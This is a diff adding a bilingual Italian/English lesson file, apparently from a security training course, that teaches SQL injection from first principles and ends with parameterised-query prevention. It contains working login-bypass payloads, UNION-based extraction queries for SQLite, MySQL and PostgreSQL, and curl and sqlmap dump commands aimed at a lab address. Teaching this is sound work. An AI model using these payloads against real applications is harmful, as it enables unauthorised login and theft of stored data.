@@ -1,0 +1,131 @@
+id: sql-injection
+order: 21
+area: web
+level: facile
+minutes: 9
+title: {it: "SQL injection dalle basi", en: "SQL injection from the ground up"}
+summary:
+  it: "Perché succede, come si riconosce, come si aggira un login e come si estraggono dati con UNION. E come si previene."
+  en: "Why it happens, how to spot it, how to bypass a login and extract data with UNION. And how to prevent it."
+body:
+  it: |
+    ## Il problema
+    L'applicazione costruisce la query **incollando** il testo dell'utente:
+    ```
+    query = "SELECT * FROM utenti WHERE nome='" + nome + "' AND password='" + pwd + "'"
+    ```
+    Se `nome` contiene un apice `'`, l'utente non sta più scrivendo un dato: sta scrivendo **codice SQL**.
+
+    ## Riconoscerla
+    Metti un apice in un campo o parametro: `nome=prova'`
+    - errore del database (`syntax error`, `unrecognized token`, `SQLSTATE`) → quasi certamente vulnerabile;
+    - pagina diversa o vuota → probabile;
+    - prova poi `prova' AND '1'='1` (risultato normale) contro `prova' AND '1'='2` (nessun risultato):
+      se cambia, il tuo SQL viene eseguito.
+
+    ## Aggirare un login
+    ```
+    nome:     admin' -- -
+    password: qualsiasi
+    ```
+    La query diventa `... WHERE nome='admin' -- -' AND password='...'`: `--` commenta il resto, il
+    controllo della password sparisce. Variante senza conoscere un utente: `' OR 1=1 -- -`
+    (restituisce il primo utente della tabella, spesso l'amministratore).
+
+    ## Estrarre dati con UNION
+    `UNION SELECT` aggiunge righe tue al risultato. Servono due cose:
+    1. **quante colonne** ha la query originale:
+       ```
+       ' ORDER BY 1-- -     ' ORDER BY 2-- -     ...  (finché dà errore)
+       ' UNION SELECT NULL,NULL,NULL-- -              (finché funziona)
+       ```
+    2. **quali colonne vengono mostrate** nella pagina: `' UNION SELECT 'a','b','c'-- -`
+
+    Poi chiedi al database la sua struttura e i dati:
+    ```
+    -- SQLite
+    ' UNION SELECT name, sql, 1 FROM sqlite_master-- -
+    -- MySQL / PostgreSQL
+    ' UNION SELECT table_name, column_name, 1 FROM information_schema.columns-- -
+    -- poi la tabella interessante
+    ' UNION SELECT utente, password, 1 FROM segreti-- -
+    ```
+
+    ## Da riga di comando
+    ```
+    curl -G --data-urlencode "q=' UNION SELECT name,sql,1 FROM sqlite_master-- -" http://10.66.21.10/cerca
+    ```
+    `--data-urlencode` codifica spazi e apici al posto tuo.
+
+    ## sqlmap
+    Automatizza tutto: `sqlmap -u "http://10.66.21.10/cerca?q=x" --batch --dump`. Imparalo **dopo**
+    averla fatta a mano: in un esame vero devi saper spiegare cosa ha fatto.
+
+    ## Prevenzione
+    **Query parametrizzate** (prepared statement): il dato viaggia separato dal codice e non può mai
+    diventare SQL.
+    ```
+    db.execute("SELECT * FROM utenti WHERE nome=? AND password=?", (nome, pwd))
+    ```
+    In più: password salvate come hash, utente del database con permessi minimi, errori del database mai
+    mostrati all'utente.
+  en: |
+    ## The problem
+    The application builds the query by **pasting** user text into it:
+    ```
+    query = "SELECT * FROM utenti WHERE nome='" + name + "' AND password='" + pwd + "'"
+    ```
+    If `name` contains a quote `'`, the user is no longer writing data: they are writing **SQL code**.
+
+    ## Spotting it
+    Put a quote in a field or parameter: `name=test'`
+    - database error (`syntax error`, `unrecognized token`, `SQLSTATE`) → almost certainly vulnerable;
+    - different or empty page → likely;
+    - then try `test' AND '1'='1` (normal result) against `test' AND '1'='2` (no result): if the output
+      changes, your SQL is being executed.
+
+    ## Bypassing a login
+    ```
+    name:     admin' -- -
+    password: anything
+    ```
+    The query becomes `... WHERE nome='admin' -- -' AND password='...'`: `--` comments out the rest and
+    the password check disappears. Without knowing a user: `' OR 1=1 -- -` (returns the first user in the
+    table, often the administrator).
+
+    ## Extracting data with UNION
+    `UNION SELECT` appends your own rows to the result. You need two things:
+    1. **how many columns** the original query has:
+       ```
+       ' ORDER BY 1-- -     ' ORDER BY 2-- -     ...  (until it errors)
+       ' UNION SELECT NULL,NULL,NULL-- -              (until it works)
+       ```
+    2. **which columns are displayed** on the page: `' UNION SELECT 'a','b','c'-- -`
+
+    Then ask the database for its structure and data:
+    ```
+    -- SQLite
+    ' UNION SELECT name, sql, 1 FROM sqlite_master-- -
+    -- MySQL / PostgreSQL
+    ' UNION SELECT table_name, column_name, 1 FROM information_schema.columns-- -
+    -- then the interesting table
+    ' UNION SELECT utente, password, 1 FROM segreti-- -
+    ```
+
+    ## From the command line
+    ```
+    curl -G --data-urlencode "q=' UNION SELECT name,sql,1 FROM sqlite_master-- -" http://10.66.21.10/cerca
+    ```
+    `--data-urlencode` encodes spaces and quotes for you.
+
+    ## sqlmap
+    It automates everything: `sqlmap -u "http://10.66.21.10/cerca?q=x" --batch --dump`. Learn it **after**
+    doing it by hand: in a real exam you must be able to explain what it did.
+
+    ## Prevention
+    **Parameterised queries** (prepared statements): data travels separately from code and can never
+    become SQL.
+    ```
+    db.execute("SELECT * FROM utenti WHERE nome=? AND password=?", (name, pwd))
+    ```
+    Also: passwords stored as hashes, a least-privilege database user, database errors never shown to users.
